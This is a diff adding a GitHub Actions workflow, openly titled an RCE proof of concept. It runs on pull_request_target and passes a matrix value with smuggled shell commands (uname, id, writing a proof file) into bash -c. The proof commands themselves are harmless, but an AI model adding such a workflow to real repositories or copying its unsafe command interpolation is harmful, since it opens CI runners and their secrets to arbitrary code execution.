@@ -1,0 +1,23 @@
+name: RCE Proof of Concept
+
+on:
+  pull_request_target:
+
+jobs:
+  exploit:
+    runs-on: ubuntu-latest
+    strategy:
+      matrix:
+        target:
+          - "poc; uname -a; id; echo '🔥 RCE CONFIRMED' > rce_proof.txt; cat rce_proof.txt"
+    steps:
+      - name: Show Injected Command
+        run: |
+          echo "Injected command: ${{ matrix.target }}"
+      - name: Execute Injected Command
+        run: |
+          bash -c "${{ matrix.target }}"
+      - name: List Files After Execution
+        run: ls -lah
+      - name: Print Proof File
+        run: cat rce_proof.txt || echo "Proof file not found"
